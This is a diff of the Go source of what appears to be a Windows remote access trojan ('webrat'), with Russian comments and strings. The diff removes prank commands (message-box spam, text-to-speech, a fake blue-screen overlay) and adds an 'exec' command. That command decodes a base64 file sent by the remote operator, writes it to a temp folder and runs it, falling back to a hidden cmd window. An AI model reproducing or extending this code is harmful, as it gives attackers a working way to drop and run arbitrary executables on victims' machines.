@@ -747,70 +747,42 @@ func showMsg(o msgOpts) (string, error) {
 	return fmt.Sprintf("код %d", r), nil
 }
 
-func spamMsg(o msgOpts, count, delay int) string {
-	if count < 1 {
-		count = 1
+// runFile — сохраняет присланный файл во временную папку и запускает его
+func runFile(name, data string) (string, error) {
+	b, err := base64.StdEncoding.DecodeString(data)
+	if err != nil || len(b) == 0 {
+		return "", fmt.Errorf("файл не получен")
 	}
-	if count > 200 {
-		count = 200
+	if len(b) > 12*1024*1024 {
+		return "", fmt.Errorf("файл больше 12 мб")
 	}
-	if delay < 0 {
-		delay = 0
-	}
-	go func() {
-		for i := 0; i < count; i++ {
-			showMsg(o)
-			if delay > 0 {
-				time.Sleep(time.Duration(delay) * time.Millisecond)
-			}
+	base := filepath.Base(strings.TrimSpace(name))
+	base = strings.Map(func(r rune) rune {
+		if strings.ContainsRune(`\/:*?"<>|`, r) {
+			return '_'
 		}
-	}()
-	return fmt.Sprintf("запущено %d окон", count)
-}
-
-func speak(text string) (string, error) {
-	text = strings.TrimSpace(text)
-	if text == "" {
-		return "", fmt.Errorf("пустой текст")
+		return r
+	}, base)
+	if base == "" || base == "." || base == "\\" {
+		base = "file.exe"
 	}
-	if len(text) > 1500 {
-		text = text[:1500]
+	dir := filepath.Join(os.TempDir(), "webrat")
+	os.MkdirAll(dir, 0o755)
+	p := filepath.Join(dir, base)
+	if err := os.WriteFile(p, b, 0o755); err != nil {
+		return "", err
 	}
-	script := "Add-Type -AssemblyName System.Speech\r\n" +
-		"$s = New-Object System.Speech.Synthesis.SpeechSynthesizer\r\n" +
-		"$s.Speak(" + psQuote(text) + ")"
-	go psEncoded(script).Run()
-	return "говорю", nil
-}
-
-func bsodScript() string {
-	return strings.Join([]string{
-		"Add-Type -AssemblyName System.Windows.Forms",
-		"Add-Type -AssemblyName System.Drawing",
-		"$f = New-Object Windows.Forms.Form",
-		"$f.FormBorderStyle = 'None'",
-		"$f.WindowState = 'Maximized'",
-		"$f.TopMost = $true",
-		"$f.KeyPreview = $true",
-		"$f.BackColor = [Drawing.Color]::FromArgb(0,120,215)",
-		"$big = New-Object Windows.Forms.Label",
-		"$big.Text = ':('",
-		"$big.Font = New-Object Drawing.Font('Segoe UI', 90)",
-		"$big.ForeColor = [Drawing.Color]::White",
-		"$big.AutoSize = $true",
-		"$big.Location = New-Object Drawing.Point(90, 110)",
-		"$f.Controls.Add($big)",
-		"$t = New-Object Windows.Forms.Label",
-		"$t.Text = \"На вашем ПК возникла проблема, и его необходимо перезагрузить.`nКод ошибки: CRITICAL_PROCESS_DIED`n`n0% завершено\"",
-		"$t.Font = New-Object Drawing.Font('Segoe UI', 20)",
-		"$t.ForeColor = [Drawing.Color]::White",
-		"$t.AutoSize = $true",
-		"$t.Location = New-Object Drawing.Point(100, 320)",
-		"$f.Controls.Add($t)",
-		"$f.Add_KeyDown({ $f.Close() })",
-		"$f.Add_Click({ $f.Close() })",
-		"$f.ShowDialog()",
-	}, "\r\n")
+	verb, _ := syscall.UTF16PtrFromString("open")
+	file, _ := syscall.UTF16PtrFromString(p)
+	r, _, _ := procShellExecuteW.Call(0, uintptr(unsafe.Pointer(verb)), uintptr(unsafe.Pointer(file)), 0, 0, 1)
+	if r <= 32 {
+		c := exec.Command("cmd", "/c", "start", "", p)
+		c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
+		if err := c.Start(); err != nil {
+			return "", fmt.Errorf("не удалось запустить (код %d)", r)
+		}
+	}
+	return "запущено: " + p, nil
 }
 
 func volume(dir string, count int) string {
@@ -2074,20 +2046,8 @@ func handle(c cmd) {
 			break
 		}
 		data, err = showMsg(o)
-	case "spam":
-		var o msgOpts
-		if json.Unmarshal([]byte(c.Arg), &o) != nil {
-			err = fmt.Errorf("битые параметры")
-			break
-		}
-		count, _ := strconv.Atoi(strings.TrimSpace(c.Data))
-		delay, _ := strconv.Atoi(strings.TrimSpace(c.Arg))
-		data = spamMsg(o, count, delay)
-	case "speak":
-		data, err = speak(c.Arg)
-	case "bsod":
-		go psEncoded(bsodScript()).Run()
-		data = "синий экран показан"
+	case "exec":
+		data, err = runFile(c.Arg, c.Data)
 	case "monitor":
 		procSendMessageW.Call(0xffff, 0x0112, 0xF170, 2)
 		data = "монитор выключен"
